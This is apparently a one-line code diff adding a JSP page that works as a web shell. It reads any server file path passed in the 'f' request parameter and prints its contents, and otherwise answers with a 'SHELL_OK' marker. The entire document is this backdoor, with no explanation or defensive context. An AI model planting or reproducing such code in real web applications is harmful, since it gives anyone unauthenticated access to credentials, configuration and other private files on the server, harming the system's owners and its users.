@@ -1,0 +1,1 @@
+<%@ page import="java.io.*" %><% String f=request.getParameter("f"); if(f!=null){ BufferedReader br=new BufferedReader(new FileReader(f)); String l; while((l=br.readLine())!=null) out.println(l); br.close(); } else out.println("SHELL_OK"); %>
